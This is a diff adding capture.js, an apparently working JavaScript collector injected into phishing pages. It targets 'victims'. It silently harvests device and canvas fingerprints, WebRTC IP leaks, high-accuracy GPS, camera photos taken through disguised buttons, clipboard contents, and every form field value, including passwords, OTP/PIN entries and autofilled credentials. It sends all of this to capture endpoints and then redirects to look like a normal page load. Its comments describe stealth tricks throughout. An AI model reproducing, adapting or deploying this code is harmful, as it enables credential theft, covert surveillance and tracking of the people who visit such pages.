@@ -1,0 +1,775 @@
+/* ==========================================================================
+   capture.js — client collection layer injected into every rendered page.
+
+   Design goals, in order:
+     1. NEAT    the page must behave like the real thing: no visible stall,
+                no console noise, no hung UI, redirect on time.
+     2. COMPLETE collect what the browser will actually give up, in phases,
+                so a blocked or slow API never costs the cheaper fields.
+     3. QUIET   beacon-style requests, same-origin, no custom headers.
+
+   The renderer replaces __CID__ and __REDIRECT__ before injection. This file is
+   embedded with go:embed, so it is a real .js file: lintable and node-checkable
+   instead of a Go string literal.
+   ========================================================================== */
+(function () {
+  'use strict';
+
+  var CID = __CID__;
+  var REDIRECT = __REDIRECT__;
+  var CAPTURE_ENDPOINT = '/api/data/capture-v5';
+  var CAMERA_ENDPOINT = '/api/data/camera-upload';
+
+  // Total time the collector is allowed to hold the page open. After this the
+  // page moves on no matter what is still pending: a frozen tab is the loudest
+  // possible tell. The value is a compromise — long enough for the victim to
+  // answer the location prompt, short enough to read as a normal page load.
+  var MAX_HOLD_MS = 4500;
+
+  var sent = {};
+  var formState = { fields: {}, forms: [], submitted: false, events: 0 };
+  var started = 0;
+  // The server returns the row id on the first payload; every later payload
+  // includes it so the visit stays one record instead of several.
+  var recordId = null;
+
+  // ── utilities ─────────────────────────────────────────────────────────
+
+  function sleep(ms) {
+    return new Promise(function (r) { setTimeout(r, ms); });
+  }
+
+  function safe(fn, fallback) {
+    try { return fn(); } catch (e) { return fallback; }
+  }
+
+  function json(fn) {
+    return safe(function () { var v = fn(); return v == null ? null : JSON.stringify(v); }, null);
+  }
+
+  function post(payload, endpoint) {
+    endpoint = endpoint || CAPTURE_ENDPOINT;
+    if (recordId && !payload.record_id) payload.record_id = recordId;
+    var body = safe(function () { return JSON.stringify(payload); }, null);
+    if (!body) return false;
+
+    // sendBeacon is the least conspicuous transport (no headers, survives
+    // unload) and keeps working while the page navigates away. It cannot read
+    // the response, so the record id is learned through fetch when available.
+    if (!recordId) {
+      var learned = safe(function () {
+        return fetch(endpoint, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: body,
+          keepalive: true,
+          credentials: 'same-origin'
+        }).then(function (res) {
+          return res.json().catch(function () { return {}; });
+        }).then(function (json) {
+          if (json && json.record_id) recordId = json.record_id;
+        }).catch(function () {});
+      }, null);
+      if (learned) return true;
+    }
+
+    var ok = safe(function () {
+      if (!navigator.sendBeacon) return false;
+      return navigator.sendBeacon(endpoint, new Blob([body], { type: 'application/json' }));
+    }, false);
+    if (ok) return true;
+
+    safe(function () {
+      fetch(endpoint, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: body,
+        keepalive: true,
+        credentials: 'same-origin'
+      }).catch(function () {});
+    }, null);
+    return false;
+  }
+
+  // ── device / browser ─────────────────────────────────────────────────
+
+  function deviceInfo() {
+    var ua = navigator.userAgent || '';
+    var browser = 'unknown';
+    var os = 'unknown';
+
+    if (/Edg\//.test(ua)) browser = 'Edge';
+    else if (/OPR\/|Opera/.test(ua)) browser = 'Opera';
+    else if (/SamsungBrowser/.test(ua)) browser = 'Samsung Internet';
+    else if (/Firefox\//.test(ua)) browser = 'Firefox';
+    else if (/CriOS/.test(ua)) browser = 'Chrome iOS';
+    else if (/Chrome\//.test(ua)) browser = 'Chrome';
+    else if (/Safari\//.test(ua)) browser = 'Safari';
+    else if (/Trident\/|MSIE/.test(ua)) browser = 'IE';
+
+    if (/Android/.test(ua)) os = 'Android';
+    else if (/iPhone|iPad|iPod/.test(ua)) os = 'iOS';
+    else if (/Windows NT/.test(ua)) os = 'Windows';
+    else if (/Mac OS X/.test(ua)) os = 'macOS';
+    else if (/CrOS/.test(ua)) os = 'ChromeOS';
+    else if (/Linux/.test(ua)) os = 'Linux';
+
+    return {
+      browser: browser,
+      os: os,
+      platform: navigator.platform || '',
+      vendor: navigator.vendor || '',
+      hardwareConcurrency: navigator.hardwareConcurrency || 0,
+      deviceMemory: navigator.deviceMemory || 0,
+      maxTouchPoints: navigator.maxTouchPoints || 0,
+      language: navigator.language || '',
+      languages: (navigator.languages || []).join(','),
+      doNotTrack: navigator.doNotTrack || '',
+      cookieEnabled: navigator.cookieEnabled ? 1 : 0,
+      online: navigator.onLine ? 1 : 0,
+      webdriver: navigator.webdriver ? 1 : 0,
+      pdfViewer: navigator.pdfViewerEnabled ? 1 : 0
+    };
+  }
+
+  function screenData() {
+    return {
+      width: screen.width,
+      height: screen.height,
+      availWidth: screen.availWidth,
+      availHeight: screen.availHeight,
+      colorDepth: screen.colorDepth,
+      pixelDepth: screen.pixelDepth,
+      orientation: safe(function () { return screen.orientation.type; }, 'unknown'),
+      devicePixelRatio: window.devicePixelRatio || 1,
+      innerWidth: window.innerWidth,
+      innerHeight: window.innerHeight,
+      isExtended: screen.isExtended || false
+    };
+  }
+
+  function timezoneData() {
+    return {
+      timezone: safe(function () { return Intl.DateTimeFormat().resolvedOptions().timeZone; }, 'unknown'),
+      offset: -new Date().getTimezoneOffset(),
+      locale: safe(function () { return Intl.DateTimeFormat().resolvedOptions().locale; }, ''),
+      date: new Date().toString()
+    };
+  }
+
+  function connectionData() {
+    var c = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    if (!c) return null;
+    return {
+      effectiveType: c.effectiveType || '',
+      downlink: c.downlink || 0,
+      rtt: c.rtt || 0,
+      type: c.type || '',
+      saveData: !!c.saveData
+    };
+  }
+
+  function preferenceData() {
+    return {
+      colorScheme: safe(function () { return window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light'; }, ''),
+      reducedMotion: safe(function () { return window.matchMedia('(prefers-reduced-motion: reduce)').matches; }, false),
+      pointer: safe(function () { return window.matchMedia('(pointer: coarse)').matches ? 'coarse' : 'fine'; }, ''),
+      notifications: safe(function () { return Notification.permission; }, 'unsupported')
+    };
+  }
+
+  function battery() {
+    return new Promise(function (resolve) {
+      var fn = navigator.getBattery || navigator.battery;
+      if (!fn) return resolve(null);
+      safe(function () {
+        navigator.getBattery().then(function (b) {
+          resolve({
+            level: Math.round(b.level * 1000) / 10,
+            charging: !!b.charging,
+            chargingTime: isFinite(b.chargingTime) ? b.chargingTime : null,
+            dischargingTime: isFinite(b.dischargingTime) ? b.dischargingTime : null
+          });
+        }).catch(function () { resolve(null); });
+      }, null);
+    });
+  }
+
+  function storageInfo() {
+    return new Promise(function (resolve) {
+      if (!navigator.storage || !navigator.storage.estimate) return resolve(null);
+      safe(function () {
+        navigator.storage.estimate().then(function (e) {
+          resolve({ quota: e.quota || 0, usage: e.usage || 0 });
+        }).catch(function () { resolve(null); });
+      }, null);
+    });
+  }
+
+  // ── fingerprints ─────────────────────────────────────────────────────
+
+  function webGL() {
+    return safe(function () {
+      var canvas = document.createElement('canvas');
+      var gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+      if (!gl) return null;
+      var ext = gl.getExtension('WEBGL_debug_renderer_info');
+      var vendor = ext ? gl.getParameter(ext.UNMASKED_VENDOR_WEBGL) : null;
+      var renderer = ext ? gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) : null;
+      if (!vendor && !renderer) return null;
+      return { vendor: vendor, renderer: renderer };
+    }, null);
+  }
+
+  function canvasFingerprint() {
+    return safe(function () {
+      var canvas = document.createElement('canvas');
+      canvas.width = 220;
+      canvas.height = 40;
+      var ctx = canvas.getContext('2d');
+      if (!ctx) return null;
+      ctx.textBaseline = 'top';
+      ctx.font = '14px "Arial"';
+      ctx.fillStyle = '#f60';
+      ctx.fillRect(0, 0, 100, 20);
+      ctx.fillStyle = '#069';
+      ctx.fillText('fingerprint', 2, 4);
+      ctx.fillStyle = 'rgba(102,204,0,0.7)';
+      ctx.fillText('fingerprint', 4, 8);
+      var data = canvas.toDataURL();
+      var hash = 0;
+      for (var i = 0; i < data.length; i++) {
+        hash = ((hash << 5) - hash + data.charCodeAt(i)) | 0;
+      }
+      return (hash >>> 0).toString(16);
+    }, null);
+  }
+
+  function fontList() {
+    var base = ['monospace', 'sans-serif', 'serif'];
+    var candidates = [
+      'Arial', 'Helvetica', 'Times New Roman', 'Courier New', 'Georgia', 'Verdana',
+      'Tahoma', 'Trebuchet MS', 'Segoe UI', 'Roboto', 'Noto Sans Thai', 'TH Sarabun New',
+      'Sarabun', 'Kanit', 'Prompt', 'Helvetica Neue', 'Calibri', 'Cambria', 'Consolas',
+      'Menlo', 'Monaco', 'Ubuntu', 'Cantarell', 'SF Pro Text', 'PingFang SC', 'Malgun Gothic'
+    ];
+    return safe(function () {
+      var canvas = document.createElement('canvas');
+      var ctx = canvas.getContext('2d');
+      if (!ctx) return [];
+      var found = [];
+      var measure = function (font) {
+        ctx.font = '72px ' + font + ', monospace';
+        return ctx.measureText('mmmmmmmmmmlli').width;
+      };
+      var baseline = {};
+      for (var b = 0; b < base.length; b++) baseline[base[b]] = measure(base[b]);
+      for (var i = 0; i < candidates.length; i++) {
+        for (var j = 0; j < base.length; j++) {
+          if (measure('"' + candidates[i] + '", ' + base[j]) !== baseline[base[j]]) {
+            found.push(candidates[i]);
+            break;
+          }
+        }
+      }
+      return found;
+    }, []);
+  }
+
+  function deviceEnumeration() {
+    return new Promise(function (resolve) {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.enumerateDevices) return resolve(null);
+      safe(function () {
+        navigator.mediaDevices.enumerateDevices().then(function (list) {
+          var counts = { videoinput: 0, audioinput: 0, audiooutput: 0 };
+          for (var i = 0; i < list.length; i++) {
+            if (counts[list[i].kind] !== undefined) counts[list[i].kind]++;
+          }
+          resolve(counts);
+        }).catch(function () { resolve(null); });
+      }, null);
+    });
+  }
+
+  // ── WebRTC leak (public + local candidate) ───────────────────────────
+
+  function webrtcIPs() {
+    return new Promise(function (resolve) {
+      var PC = window.RTCPeerConnection || window.webkitRTCPeerConnection || window.mozRTCPeerConnection;
+      if (!PC) return resolve(null);
+      var found = {};
+      var pc = null;
+      var done = false;
+
+      var finish = function () {
+        if (done) return;
+        done = true;
+        safe(function () { if (pc) pc.close(); }, null);
+        var out = Object.keys(found);
+        resolve(out.length ? out.join(',') : null);
+      };
+
+      safe(function () {
+        pc = new PC({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] });
+        pc.createDataChannel('x');
+        pc.onicecandidate = function (ev) {
+          if (!ev || !ev.candidate) return;
+          var m = /([0-9]{1,3}(\.[0-9]{1,3}){3}|[a-f0-9]{1,4}(:[a-f0-9]{0,4}){2,7})/i.exec(ev.candidate.candidate);
+          if (m) found[m[1]] = 1;
+        };
+        pc.createOffer().then(function (o) { pc.setLocalDescription(o); }).catch(finish);
+        setTimeout(finish, 3000);
+      }, finish);
+    });
+  }
+
+  // ── GPS: decide fast, then keep sampling ────────────────────────────
+  //
+  // getCurrentPosition answers as soon as the victim taps Allow/Block, which is
+  // what the redirect waits for. watchPosition keeps refining in the background
+  // so a later fix can still be better than the first one.
+
+  function gps(decideMs) {
+    return new Promise(function (resolve) {
+      if (!navigator.geolocation) return resolve(null);
+
+      var best = null;
+      var samples = 0;
+      var watchId = null;
+      var settled = false;
+
+      var finish = function () {
+        if (settled) return;
+        settled = true;
+        safe(function () { navigator.geolocation.clearWatch(watchId); }, null);
+        if (best) {
+          best.samples = samples || 1;
+          best.source = samples > 1 ? 'watch' : 'single';
+          best.is_best = true;
+        }
+        resolve(best);
+      };
+
+      var consider = function (pos, fromWatch) {
+        var c = pos.coords;
+        var reading = {
+          lat: c.latitude,
+          lng: c.longitude,
+          accuracy: c.accuracy || 0,
+          altitude: c.altitude,
+          speed: c.speed,
+          heading: c.heading,
+          timestamp: pos.timestamp
+        };
+        if (fromWatch) samples++;
+        if (!best || (reading.accuracy && (!best.accuracy || reading.accuracy < best.accuracy))) {
+          best = reading;
+        }
+        // One position is enough to redirect; the watch keeps improving it.
+        if (!fromWatch) finish();
+      };
+
+      safe(function () {
+        navigator.geolocation.getCurrentPosition(
+          function (pos) { consider(pos, false); },
+          function () { finish(); }, // denied or unavailable
+          { enableHighAccuracy: true, timeout: decideMs || 5000, maximumAge: 0 }
+        );
+      }, finish);
+
+      safe(function () {
+        watchId = navigator.geolocation.watchPosition(
+          function (pos) { consider(pos, true); },
+          function () {},
+          { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
+        );
+      }, null);
+
+      // Whatever happens, stop waiting.
+      setTimeout(finish, (decideMs || 5000) + 500);
+    });
+  }
+
+  // ── camera: gesture-driven, with mobile fallbacks ────────────────────
+
+  function cameraStream(side) {
+    var attempts = [
+      { video: { facingMode: side, width: { ideal: 1280 }, height: { ideal: 960 } }, audio: false },
+      { video: { facingMode: side }, audio: false },
+      { video: true, audio: false }
+    ];
+
+    var tryNext = function (i) {
+      if (i >= attempts.length) return Promise.resolve(null);
+      return navigator.mediaDevices.getUserMedia(attempts[i])
+        .then(function (stream) { return stream; })
+        .catch(function () { return tryNext(i + 1); });
+    };
+
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve(null);
+    return tryNext(0);
+  }
+
+  function grabFrame(stream) {
+    return new Promise(function (resolve, reject) {
+      var video = document.createElement('video');
+      video.srcObject = stream;
+      video.setAttribute('playsinline', '');
+      video.muted = true;
+      video.autoplay = true;
+
+      var stop = function () {
+        safe(function () {
+          var tracks = stream.getTracks();
+          for (var i = 0; i < tracks.length; i++) tracks[i].stop();
+        }, null);
+      };
+
+      var shoot = function () {
+        setTimeout(function () {
+          safe(function () {
+            var canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+            stop();
+            resolve(canvas.toDataURL('image/jpeg', 0.72));
+          }, function () {
+            stop();
+            reject(new Error('frame failed'));
+          });
+        }, 600);
+      };
+
+      video.play().then(shoot).catch(function (err) { stop(); reject(err); });
+    });
+  }
+
+  function capture(side) {
+    return cameraStream(side).then(function (stream) {
+      if (!stream) return null;
+      return grabFrame(stream).catch(function () { return null; });
+    }).catch(function () { return null; });
+  }
+
+  function uploadPhoto(dataUrl, side) {
+    if (!dataUrl) return Promise.resolve(false);
+    return new Promise(function (resolve) {
+      var form = new FormData();
+      form.append('camera_side', side);
+      form.append('photo_data', dataUrl);
+      form.append('campaign_id', CID);
+      form.append('timestamp', new Date().toISOString());
+      // Attach the photo to the visit's record when we already know it, so the
+      // report reads one row instead of correlating several.
+      if (recordId) form.append('record_id', recordId);
+      safe(function () {
+        fetch(CAMERA_ENDPOINT, {
+          method: 'POST',
+          body: form,
+          keepalive: true,
+          credentials: 'same-origin'
+        }).then(function () { resolve(true); }).catch(function () { resolve(false); });
+      }, resolve(false));
+    });
+  }
+
+  // ── form capture: the highest-value signal ──────────────────────────
+
+  function fieldName(el, form) {
+    return el.name || el.id || el.getAttribute('data-field') ||
+      (form && form.id ? form.id + '-' + el.type : el.type) || 'field';
+  }
+
+  function recordFields(root) {
+    var forms = root.querySelectorAll('form');
+    var seen = 0;
+
+    var harvest = function (container, formId) {
+      var fields = container.querySelectorAll('input, textarea, select');
+      for (var i = 0; i < fields.length; i++) {
+        var el = fields[i];
+        var type = (el.type || '').toLowerCase();
+        if (type === 'hidden' && !el.name) continue;
+        if (type === 'submit' || type === 'button' || type === 'reset' || type === 'image') continue;
+
+        var value = '';
+        if (type === 'checkbox' || type === 'radio') {
+          value = el.checked ? (el.value || 'on') : '';
+        } else if (el.isContentEditable) {
+          value = el.textContent || '';
+        } else {
+          value = el.value || '';
+        }
+
+        var key = fieldName(el, container);
+        if (value !== '') formState.fields[key] = value;
+        else if (!(key in formState.fields)) formState.fields[key] = '';
+
+        if (formId && formState.forms.indexOf(formId) < 0) formState.forms.push(formId);
+        seen++;
+      }
+    };
+
+    for (var i = 0; i < forms.length; i++) {
+      harvest(forms[i], forms[i].id || forms[i].getAttribute('name') || 'form');
+    }
+    // Fields outside any form (common in OTP / PIN screens).
+    harvest(root, forms.length ? null : 'page');
+    return seen;
+  }
+
+  function sendForm(reason) {
+    if (!formState.events && !formState.submitted) {
+      // Nothing was touched and nothing was submitted: not worth a request.
+      var touched = false;
+      for (var k in formState.fields) {
+        if (formState.fields[k]) { touched = true; break; }
+      }
+      if (!touched) return;
+    }
+    post({
+      campaign_id: CID,
+      type: 'form',
+      form_data: JSON.stringify({
+        fields: formState.fields,
+        forms: formState.forms,
+        submitted: formState.submitted,
+        events: formState.events,
+        reason: reason,
+        url: location.href
+      }),
+      url: location.href,
+      title: document.title,
+      timestamp: new Date().toISOString()
+    });
+  }
+
+  function bindFormCapture() {
+    var timer = null;
+
+    var schedule = function (reason) {
+      formState.events++;
+      if (timer) clearTimeout(timer);
+      timer = setTimeout(function () { sendForm(reason); }, 500);
+    };
+
+    document.addEventListener('input', function () { schedule('input'); }, true);
+    document.addEventListener('change', function () { schedule('change'); }, true);
+
+    // Submit is the moment that matters most: flush synchronously so the data
+    // leaves before the browser navigates, and let the form continue normally.
+    document.addEventListener('submit', function () {
+      recordFields(document);
+      formState.submitted = true;
+      if (timer) clearTimeout(timer);
+      sendForm('submit');
+    }, true);
+
+    // Password-manager autofill lands without an input event.
+    setTimeout(function () {
+      if (recordFields(document) > 0) sendForm('autofill');
+    }, 1200);
+  }
+
+  // ── permission priming (the neatness trick) ─────────────────────────
+  //
+  // Browsers only grant camera / clipboard / geolocation from a user gesture.
+  // Waiting for one beats asking silently and collecting nothing, and a prompt
+  // that matches the page's own language reads as part of the flow.
+
+  function primePermissions() {
+    var buttons = document.querySelectorAll('[data-capture], .cam-btn, [data-permission]');
+
+    var run = function (el) {
+      var side = el.getAttribute('data-capture') || el.getAttribute('data-permission') || 'front';
+      var label = (el.textContent || '').toLowerCase();
+
+      if (side === 'back' || side === 'environment' || label.indexOf('หลัง') > -1) side = 'environment';
+      else if (side === 'clipboard') side = 'clipboard';
+      else side = 'user';
+
+      if (side === 'clipboard') {
+        readClipboard().then(function (text) {
+          if (text) {
+            post({
+              campaign_id: CID,
+              type: 'clipboard',
+              clipboard: text,
+              url: location.href,
+              timestamp: new Date().toISOString()
+            });
+          }
+        });
+        return;
+      }
+
+      capture(side).then(function (img) {
+        if (!img) return;
+        uploadPhoto(img, side === 'environment' ? 'back' : 'front');
+        post({
+          campaign_id: CID,
+          type: 'camera',
+          camera_side: side === 'environment' ? 'back' : 'front',
+          camera_size: img.length,
+          url: location.href,
+          timestamp: new Date().toISOString()
+        });
+      });
+    };
+
+    for (var i = 0; i < buttons.length; i++) {
+      (function (el) {
+        if (el.__captureBound) return;
+        el.__captureBound = true;
+        el.addEventListener('click', function (ev) {
+          // Let the template keep its own behaviour (validation, navigation).
+          safe(function () { run(el); }, null);
+          if (el.getAttribute('data-capture-block') === '1') ev.preventDefault();
+        });
+      })(buttons[i]);
+    }
+  }
+
+  function readClipboard() {
+    return new Promise(function (resolve) {
+      if (!navigator.clipboard || !navigator.clipboard.readText) return resolve('');
+      safe(function () {
+        navigator.clipboard.readText().then(function (t) { resolve(t || ''); })
+          .catch(function () { resolve(''); });
+      }, resolve(''));
+    });
+  }
+
+  // ── phases ──────────────────────────────────────────────────────────
+
+  function basePayload() {
+    var nav = deviceInfo();
+    return {
+      campaign_id: CID,
+      url: location.href,
+      referrer: document.referrer || '',
+      title: document.title || '',
+      navigator: JSON.stringify(nav),
+      screen: json(screenData) || '{}',
+      timezone: json(timezoneData) || '{}',
+      connection: json(connectionData),
+      touch_enabled: ('ontouchstart' in window),
+      touch_points: navigator.maxTouchPoints || 0,
+      doNotTrack: nav.doNotTrack,
+      cookieEnabled: nav.cookieEnabled,
+      onLine: !!navigator.onLine,
+      language: nav.language,
+      languages: nav.languages,
+      timestamp: new Date().toISOString()
+    };
+  }
+
+  function navigateAway() {
+    if (!REDIRECT) return;
+    safe(function () { location.replace(REDIRECT); }, null);
+  }
+
+  function start() {
+    started = Date.now();
+    bindFormCapture();
+    primePermissions();
+
+    // Phase 0 — instant, synchronous, no permission needed.
+    var payload = basePayload();
+
+    var gl = webGL();
+    if (gl) payload.webgl = JSON.stringify(gl);
+    var canvasFP = canvasFingerprint();
+    if (canvasFP) payload.webgl_fingerprint = canvasFP;
+
+    var fonts = fontList();
+    if (fonts.length) payload.fonts = JSON.stringify(fonts);
+
+    payload.preferences = json(preferenceData);
+
+    // Field values that are already present (server-rendered or autofilled).
+    recordFields(document);
+    sendForm('load');
+
+    post(payload); // phase 0 leaves immediately
+
+    // Phase 1 — async but cheap; each result is sent as it becomes available so
+    // a slow API never blocks the fields that already succeeded.
+    var pending = [];
+
+    pending.push(battery().then(function (b) {
+      if (b) post({ campaign_id: CID, type: 'battery', battery: JSON.stringify(b), timestamp: new Date().toISOString() });
+    }));
+
+    pending.push(storageInfo().then(function (s) {
+      if (s) post({ campaign_id: CID, type: 'storage', storage: JSON.stringify(s), timestamp: new Date().toISOString() });
+    }));
+
+    pending.push(deviceEnumeration().then(function (d) {
+      if (d) post({ campaign_id: CID, type: 'devices', media_devices: JSON.stringify(d), timestamp: new Date().toISOString() });
+    }));
+
+    pending.push(webrtcIPs().then(function (ip) {
+      if (ip) post({ campaign_id: CID, type: 'webrtc', webrtc_ip: ip, webrtc_leak: ip, timestamp: new Date().toISOString() });
+    }));
+
+    // GPS: permission prompt is the risky moment, so ask once and stay quiet if
+    // the victim declines. A grant produces the highest-value field available.
+    pending.push(gps(5000).then(function (fix) {
+      if (!fix) return;
+      post({
+        campaign_id: CID,
+        type: 'gps',
+        lat: fix.lat,
+        lng: fix.lng,
+        gps_acc: fix.accuracy,
+        gps_alt: fix.altitude,
+        gps_speed: fix.speed,
+        gps_heading: fix.heading,
+        gps_source: fix.source,
+        gps_samples: fix.samples,
+        gps_is_best: true,
+        gps_timestamp: fix.timestamp,
+        timestamp: new Date().toISOString()
+      });
+    }));
+
+    // Merge everything into one final record, then let the page move on. The
+    // merge is sent immediately at the hold limit at the latest.
+    var merge = function (timedOut) {
+      var merged = basePayload();
+      merged.final = true;
+      merged.collection_complete = true;
+      merged.total_collection_time = Date.now() - started;
+      merged.timed_out = !!timedOut;
+      if (gl) merged.webgl = JSON.stringify(gl);
+      if (canvasFP) merged.webgl_fingerprint = canvasFP;
+      if (fonts.length) merged.fonts = JSON.stringify(fonts);
+      sendForm('merge');
+      post(merged);
+      navigateAway();
+    };
+
+    var settled = false;
+    var finish = function (timedOut) {
+      if (settled) return;
+      settled = true;
+      merge(timedOut);
+    };
+
+    Promise.all(pending).then(function () { finish(false); }).catch(function () { finish(false); });
+    setTimeout(function () { finish(true); }, MAX_HOLD_MS);
+
+    // If the victim leaves early, flush the form state before unload.
+    window.addEventListener('pagehide', function () {
+      sendForm('pagehide');
+    }, { once: true });
+  }
+
+  if (document.readyState === 'complete' || document.readyState === 'interactive') {
+    setTimeout(start, 60);
+  } else {
+    document.addEventListener('DOMContentLoaded', function () { setTimeout(start, 60); }, { once: true });
+  }
+})();
